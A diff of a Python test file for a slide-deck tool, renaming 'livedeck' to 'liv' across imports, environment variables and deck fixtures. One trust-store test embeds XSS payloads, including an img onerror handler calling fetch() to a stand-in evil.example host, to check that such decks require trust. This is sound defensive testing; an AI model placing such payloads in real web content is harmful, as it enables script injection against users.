@@ -10,8 +10,8 @@ from pathlib import Path
 import pytest
 from PIL import Image
 
-from livedeck import cache, lint, ops, trust
-from livedeck.model import EXTRA_TYPES, Deck
+from liv import cache, lint, ops, trust
+from liv.model import EXTRA_TYPES, Deck
 
 
 def _png_bytes(size=(160, 120), color="teal") -> bytes:
@@ -31,9 +31,9 @@ def _make_html_deck(tmp_path: Path, doc: dict, name: str = "talk.html") -> Path:
     doc_json = json.dumps(doc, ensure_ascii=False).replace("</", "<\\/")
     html_path = tmp_path / name
     html_path.write_text(
-        '<!doctype html>\n<html lang="en" data-livedeck="2"><head><meta charset="utf-8"></head><body>\n'
-        f'<script id="livedeck-doc" type="application/json">{doc_json}</script>\n'
-        '<script id="livedeck-assets" type="application/json">{}</script>\n'
+        '<!doctype html>\n<html lang="en" data-liv="2"><head><meta charset="utf-8"></head><body>\n'
+        f'<script id="liv-doc" type="application/json">{doc_json}</script>\n'
+        '<script id="liv-assets" type="application/json">{}</script>\n'
         '</body></html>\n',
         encoding="utf-8",
     )
@@ -45,7 +45,7 @@ def test_model_check_and_resolved_for_html_widgets(tmp_path: Path):
     assert "html" in EXTRA_TYPES
 
     bad = _make_yaml_deck(tmp_path / "bad", """\
-livedeck: 1
+liv: 1
 slides:
   - id: s1
     template: free
@@ -64,7 +64,7 @@ slides:
     assert any("missing_poster: missing poster figures/missing.png" in m for m in msgs)
 
     good = _make_yaml_deck(tmp_path / "good", """\
-livedeck: 1
+liv: 1
 slides:
   - id: s1
     template: free
@@ -135,7 +135,7 @@ slides:
 def test_model_resolved_poster_asset_id_in_html_deck(tmp_path: Path):
     png = _png_bytes()
     html_path = _make_html_deck(tmp_path, {
-        "livedeck": 2,
+        "liv": 2,
         "slides": [
             {
                 "id": "s1",
@@ -160,10 +160,10 @@ def test_model_resolved_poster_asset_id_in_html_deck(tmp_path: Path):
 
 # ======================================================================================================== ops.py ===
 def test_ops_add_set_html_deco_and_undo_on_yaml_and_html(monkeypatch, tmp_path: Path):
-    monkeypatch.setenv("LIVEDECK_CACHE_DIR", str(tmp_path / "cache"))
+    monkeypatch.setenv("LIV_CACHE_DIR", str(tmp_path / "cache"))
 
     yaml_deck = _make_yaml_deck(tmp_path / "yaml_deck", """\
-livedeck: 1
+liv: 1
 slides:
   - id: s1
     template: free
@@ -172,7 +172,7 @@ slides:
       - {id: note, type: text, text: Plain text, box: [50, 50, 200, 40]}
 """)
     html_path = _make_html_deck(tmp_path, {
-        "livedeck": 2,
+        "liv": 2,
         "slides": [
             {
                 "id": "s1",
@@ -270,7 +270,7 @@ slides:
 def test_lint_widget_rules_and_words_exclusion(tmp_path: Path):
     (tmp_path / "figures").mkdir()
     (tmp_path / "figures" / "p.png").write_bytes(_png_bytes())
-    (tmp_path / "deck.yaml").write_text(r"""livedeck: 1
+    (tmp_path / "deck.yaml").write_text(r"""liv: 1
 slides:
   - id: w_bounds
     template: free
@@ -346,12 +346,12 @@ slides:
 # ====================================================================================================== trust.py ===
 def test_trust_store_xss_html_and_path_invalidation(monkeypatch, tmp_path: Path):
     trust_path = tmp_path / "cfg" / "trusted.json"
-    monkeypatch.setenv("LIVEDECK_TRUST_FILE", str(trust_path))
+    monkeypatch.setenv("LIV_TRUST_FILE", str(trust_path))
     assert trust.trust_file() == trust_path
 
     # 1. Deck with no active html/js (css/poster only) is implicitly trusted
     no_active = _make_html_deck(tmp_path, {
-        "livedeck": 2,
+        "liv": 2,
         "slides": [{"id": "s1", "template": "free", "extras": [
             {"id": "w", "type": "html", "box": [0, 0, 200, 100], "css": ".x{}", "poster": "data:image/png;base64,AA=="}
         ]}],
@@ -364,7 +364,7 @@ def test_trust_store_xss_html_and_path_invalidation(monkeypatch, tmp_path: Path)
 
     # 2. Deck with inline HTML5 event-handler XSS (empty js, non-empty html) MUST require trust!
     xss_path = _make_html_deck(tmp_path, {
-        "livedeck": 2,
+        "liv": 2,
         "slides": [{"id": "s1", "template": "free", "extras": [
             {"id": "w", "type": "html", "box": [0, 0, 200, 100], "html": '<img src="x" onerror="fetch(\'https://evil.example\')">'}
         ]}],
@@ -389,13 +389,13 @@ def test_trust_store_xss_html_and_path_invalidation(monkeypatch, tmp_path: Path)
     ops.apply(d_xss, {"op": "set_html", "at": "s1/w", "html": "<img src=x onerror=alert(2)>"})
     assert trust.is_trusted(xss_path, d_xss) is False
 
-    # Re-allow under XDG_CONFIG_HOME fallback when LIVEDECK_TRUST_FILE is unset
-    monkeypatch.delenv("LIVEDECK_TRUST_FILE")
+    # Re-allow under XDG_CONFIG_HOME fallback when LIV_TRUST_FILE is unset
+    monkeypatch.delenv("LIV_TRUST_FILE")
     xdg_cfg = tmp_path / "xdg"
     monkeypatch.setenv("XDG_CONFIG_HOME", str(xdg_cfg))
-    assert trust.trust_file() == xdg_cfg / "livedeck" / "trusted.json"
+    assert trust.trust_file() == xdg_cfg / "liv" / "trusted.json"
     d_js = Deck.load(_make_html_deck(tmp_path, {
-        "livedeck": 2,
+        "liv": 2,
         "slides": [{"id": "s1", "template": "free", "extras": [
             {"id": "w", "type": "html", "box": [0, 0, 200, 100], "js": "export function mount(){}"}
         ]}],
